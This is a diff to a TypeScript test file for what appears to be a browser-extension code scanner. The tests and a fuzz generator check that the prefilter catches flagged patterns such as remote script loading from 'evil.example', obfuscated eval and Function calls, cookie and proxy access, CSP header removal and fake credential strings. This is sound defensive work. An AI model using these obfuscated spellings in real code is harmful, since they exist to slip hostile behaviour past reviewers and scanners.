@@ -1,8 +1,10 @@
+import { parse } from 'acorn';
 import { strToU8 } from 'fflate';
 import { describe, expect, it } from 'vitest';
 import { analyseCode } from './code';
 import { Grams } from './grams';
 import { ALWAYS_PARSE, findPlaces } from './prefilter';
+import { QuietBlocks } from './skip';
 
 const pad = `/*${' '.repeat(ALWAYS_PARSE)}*/`;
 const grams = new Grams();
@@ -11,6 +13,18 @@ const places = (script: string) => {
   return findPlaces(script, grams);
 };
 const key = (s: string) => `const k = "${s}";`;
+const setsSrc = (s: string) => `const s = document.createElement("script"); ${s}`;
+
+function parses(source: string): boolean {
+  return (['script', 'module'] as const).some((sourceType) => {
+    try {
+      parse(source, { ecmaVersion: 'latest', sourceType });
+      return true;
+    } catch {
+      return false;
+    }
+  });
+}
 
 /** One script per rule in code.ts, some written to hide the word a plain search would look for. */
 const FLAGGED = [
@@ -20,9 +34,13 @@ const FLAGGED = [
  
   'c.webRequest.onHeadersReceived.addListener(f, {}, ["blocking"])', 'c.webRequest.onBeforeSendHeaders.addListener(f, {}, ["blocking"])', 'chrome.tabs.executeScript(1, { code: p })',
   'import("https://evil.example/x.js")', 'import(("https:\\/\\/evil.example/x.js"))', 'import(/* a */ "//evil.example/x.js")', 'const s = document.createElement("script"); s.src = "https://cdn.example/x.js";',
+  setsSrc('s.src ||= "https://cdn.example/x.js"'), setsSrc('s.src += "https://cdn.example/x.js"'), setsSrc('s[("src") /* a */] = "https://cdn.example/x.js"'),
+  'window[("eval")](x)', 'window["ev\\\u2028al"](x)', 'Function/*) */(s)', 'eval\n--> a\n(x)', '// a\\\neval(x)', 'chrome.cookies.getAll/*{ url: */({})',
+  'chrome["cookies"][("getAll")]({})', 'chrome[("management")]["setEnabled"](i)', 'chrome[("proxy")].settings.set({})',
   'r({ header: "Content-Security-Policy", operation: "remove" })', 'r({ header: "\\x78-frame-options", operation: "r\\emove" })',
   Array.from({ length: 20 }, (_, i) => `var _0x${(0xa000 + i).toString(16)};`).join(''),
   key('AKIAABCDEFGHIJKLMNOP'), key(`-----BEGIN PRIVATE KEY-----\\n${'MIIEvQIBADANBgkq'.repeat(4)}`), key(`ghp_${'a1'.repeat(18)}`), key('xoxb-1234567890-abcdef'), key(`sk_live_${'a'.repeat(24)}`), key(`sk-ant-${'a'.repeat(40)}`),
+  ...['\\xe9', '\\x22', '\\u4e00', '\\x5c', '\\"', '\\\\'].map((before) => key(`caf${before}AKIAABCDEFGHIJKLMNOP`)), key(`-----BEGIN PRIVATE KEY-----\\u2028${'MIIEvQIBADANBgkq'.repeat(4)}`),
 ];
 
 describe('prefilter', () => {
@@ -42,6 +60,58 @@ describe('prefilter', () => {
     expect(found.rules.length + found.fails.length).toBeGreaterThan(0);
     // Small scripts are read in full.
     expect(found).toEqual(read(wrapped));
+  });
+
+  it('finds each rule however its code is spelled', () => {
+    // The same numbers on every run.
+    let seed = 7;
+    const random = (n: number): number => {
+      seed = (Math.imul(seed, 1103515245) + 12345) >>> 0;
+      return (seed >>> 8) % n;
+    };
+    const pick = (list: string[]): string => list[random(list.length)] as string;
+    const gap = (): string => (random(4) ? '' : pick([' ', '\n', '\u2028', '\ufeff', '/* ) */', '/*("a")*/', '/*{ url: */', '// a\\\n', '// "\n', '<!-- a\n', '\n--> a\n']));
+    const hex = (c: string, size: number): string => c.charCodeAt(0).toString(16).padStart(size, '0');
+    const name = (text: string): string => [...text].map((c) => (random(12) ? c : pick([`\\u${hex(c, 4)}`, `\\u{${hex(c, 6)}}`]))).join('');
+    const quoted = (text: string): string => {
+      const quote = pick(['"', "'"]);
+      const letter = (c: string): string => pick([`\\x${hex(c, 2)}`, `\\u${hex(c, 4)}`, `\\u{${hex(c, 1)}}`, ...(/["\\]/.test(c) ? [`\\${c}`] : [`\\\n${c}`, `\\\r\n${c}`, `\\\u2028${c}`])]);
+      return quote + [...text].map((c) => (random(12) && !/["\\]/.test(c) ? c : letter(c))).join('') + quote;
+    };
+    const inBrackets = (text: string): string => (random(3) ? text : `(${gap()}${text}${gap()})`);
+    const path = (names: string): string => {
+      const [first = '', ...rest] = names.split('.');
+      let out = name(first);
+      for (const n of rest) {
+        const dot = pick(['.', '.', '?.']);
+        out = inBrackets(out) + gap() + (random(2) ? dot + gap() + name(n) : `${dot === '.' ? '' : dot}${gap()}[${gap()}${inBrackets(quoted(n))}${gap()}]`);
+      }
+      return inBrackets(out) + gap();
+    };
+    const url = (): string => gap() + inBrackets(quoted('https://a.example/x.js')) + gap();
+    const call = (names: string, args: string): string => `${path(names)}${pick(['', '', '?.'])}${gap()}(${gap()}${args}${gap()})`;
+    const codes = [
+      () => call(pick(['eval', 'window.eval', 'self.eval']), pick(['q', '`${q}`'])),
+      () => call(pick(['Function', 'window.Function']), `"a",${gap()} q`),
+      () => call('chrome.management.setEnabled', 'i, !1'),
+      () => call('chrome.proxy.settings.set', '{}'),
+      () => call('chrome.cookies.getAll', pick(['', '{}', '{ storeId }'])),
+      () => call('chrome.tabs.executeScript', '1, { code: q }'),
+      () => call('chrome.webRequest.onHeadersReceived.addListener', `f, {}, [${quoted('blocking')}]`),
+      () => call('importScripts', url()),
+      () => `import${gap()}(${url()})`,
+      () => `document.createElement("script");\n${path('s.src').replaceAll('?.[', '[').replaceAll('?.', '.')}${pick(['=', '+=', '||=', '&&=', '??=', '**=', '>>>='])}${url()}`,
+      () => `r({ header:${gap()}${inBrackets(quoted('Content-Security-Policy'))}, operation: ${quoted('remove')} })`,
+      () => `const k = ${quoted(`${pick(['', 'é', '"', '\\', '-', ' '])}AKIAABCDEFGHIJKLMNOP`)}`,
+    ];
+    let found = 0;
+    for (let i = 0; i < 5_500; i++) {
+      const source = `function f() {${gap()}${(codes[i % codes.length] as () => string)()}\n}`;
+      if (!parses(source)) continue;
+      found++;
+      if (new QuietBlocks(source, places(source) ?? [0, 1]).endOf(source.indexOf('{')) !== -1) expect(source).toBe('');
+    }
+    expect(found).toBeGreaterThan(5000);
   });
 
   it('points at the place in the source, whatever escapes come before it', () => {
